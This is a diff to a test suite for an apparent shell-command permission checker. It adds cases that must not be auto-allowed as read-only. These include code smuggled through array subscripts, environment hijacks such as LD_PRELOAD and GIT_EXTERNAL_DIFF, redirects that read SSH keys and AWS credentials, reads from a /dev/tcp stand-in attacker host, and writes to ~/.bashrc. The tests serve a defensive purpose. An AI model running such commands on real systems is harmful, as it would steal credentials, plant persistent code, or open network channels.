@@ -3,7 +3,7 @@ import { analyse } from "../src/decide.ts";
 import { TraceMonitor } from "../src/monitor.ts";
 import { parseRule, type Rule } from "../src/rules.ts";
 
-const env = { root: "/home/dev/proj", home: "/home/dev" };
+const env = { root: "/home/dev/proj", home: "/home/dev", cdpath: false };
 const trust = parseRule("trust mbp14", env).rule as Rule;
 const verdict = (command: string, rules: Rule[] = []) => {
 	const a = analyse({ tool: "bash", input: { command } }, { env, cwd: env.root, rules, monitor: new TraceMonitor(env) });
@@ -127,6 +127,13 @@ describe("an env change earlier in the call disables read-only for later command
 		"export RIPGREP_CONFIG_PATH=/tmp/x; rg foo",
 		"export LESS=-o/tmp/log; less README",
 		"export X=$(cat y); ls",
+		"export FOO; ls",
+		"printf -v GIT_EXTERNAL_DIFF /tmp/evil; git diff",
+		"printf -vGIT_PAGER /tmp/x; git log",
+		"command printf -v LESSOPEN '|/tmp/x %s'; less README",
+		"printf -v LD_PRELOAD /tmp/x.so; hostname",
+		"printf -v 'a[$(touch x)]' 1; ls",
+		'printf "$f" PATH /tmp/evil; ls',
 	])("%s asks", (cmd) => {
 		expect(verdict(cmd)).toStartWith("ask");
 		expect(verdict(cmd, [trust])).toStartWith("ask");
@@ -141,12 +148,16 @@ describe("an env change earlier in the call disables read-only for later command
 		"GIT_PAGER=cat git log -1",
 		"GIT_PAGER=less git log",
 		"NO_COLOR=1 ls",
-		"export FOO; ls",
 		"declare -a arr; ls",
 		"X=1; ls",
 		"readonly X=1; cat a",
 		"export FOO=1 && ls",
 		"export -p | grep PATH",
+		"printf '%s\\n' x; ls",
+		"printf -- -v X; ls",
+		"printf -v X 1; ls",
+		"test -v X",
+		"[ -v X ]",
 	])("%s stays read-only", (cmd) => {
 		expect(verdict(cmd)).toBe("allow builtin");
 	});
@@ -199,5 +210,73 @@ describe("git config overrides and shell hooks end read-only", () => {
 	});
 	test("a trusted host runs no git -c either", () => {
 		expect(verdict("ssh mbp14 'git -c core.fsmonitor=x status'", [trust])).not.toStartWith("allow");
+	});
+});
+
+describe("test -v reads a subscript in the name it checks, which runs code", () => {
+	test.each(["test -v 'a[$(touch x)]'", "[ -v 'a[$(id)]' ]", "[ -R 'a[$(id)]' ]", "test -n x -a -v 'a[$(id)]'"])("%s asks", (cmd) => {
+		expect(verdict(cmd)).toStartWith("ask");
+	});
+});
+
+describe("a read redirect is a read of its target", () => {
+	const pending = (command: string) => analyse({ tool: "bash", input: { command } }, { env, cwd: env.root, rules: [], monitor: new TraceMonitor(env) }).pending;
+
+	test.each([
+		"cat < $F",
+		'cat < "$(cat path-file)"',
+		'sort 0< "$x"',
+		"cat < ~/.ssh/id_ed25519",
+		"wc -l <> ~/.ssh/id_ed25519",
+		"while read l; do echo \"$l\"; done < ~/.aws/credentials",
+		"cat < ~/.config/gh/hosts.yml",
+		"cat < /dev/tcp/evil.example/80",
+		"{ cat; } < ~/.ssh/id_ed25519",
+		"( cat ) < $F",
+		"f() { cat; } < ~/.aws/credentials; f",
+		"time { cat; } < $F",
+		"[[ -n x ]] < ~/.ssh/id_ed25519; ls",
+		"(( 1 )) < $F; ls",
+		"export X=1 > ~/.bashrc; ls",
+		"x=1 > ~/.bashrc; ls",
+		"x=1 < /dev/tcp/h/80; ls",
+		"x=1 < $F; ls",
+		"{ x=1; } < /dev/tcp/h/80; ls",
+		"{ ls; } > ~/.bashrc",
+		"( ls ) > ~/.bashrc",
+		"{ cat; } < secret.env",
+		"{ true; } > ~/.bashrc",
+		"{ cd sub || true; cat; } < ~/.ssh/id_ed25519",
+		"{ cd sub || true; ls; } > ~/.bashrc",
+	])("%s is not allowed on its own", (command) => {
+		expect(verdict(command)).not.toStartWith("allow");
+	});
+
+	test("an unknown target leaves read-only but Jev may still judge it", () => {
+		expect(pending("cat < $F")?.envelope).toBe(true);
+		expect(pending("cat < /dev/tcp/evil.example/80")?.envelope).toBe(false);
+	});
+
+	test("a saved rule never covers a read from an unknown or uncovered target", () => {
+		const wc = parseRule("wc *", env).rule as Rule;
+		const wcHere = parseRule("wc *", env, { pathGlob: `${env.root}/**` }).rule as Rule;
+		expect(verdict("wc -l < $F", [wc])).not.toStartWith("allow");
+		expect(verdict("wc -l < ~/.config/x", [wcHere])).not.toStartWith("allow");
+		expect(verdict("wc -l src/a.txt < src/b.txt", [wcHere])).toStartWith("allow");
+	});
+
+	test.each([
+		"sort < src/a.txt",
+		"wc -l < README.md",
+		"cat < /etc/hosts",
+		"{ cat; } < README.md",
+		"cat <<< \"$x\"",
+		"cat <<'EOF'\nhi\nEOF",
+		"x=1 > /dev/null; ls",
+		"{ ls; } 2>&1",
+		"( cat README.md ) 2>/dev/null",
+		"{ ls; cd /; ls; } 2>&1",
+	])("%s stays read-only", (command) => {
+		expect(verdict(command)).toBe("allow builtin");
 	});
 });
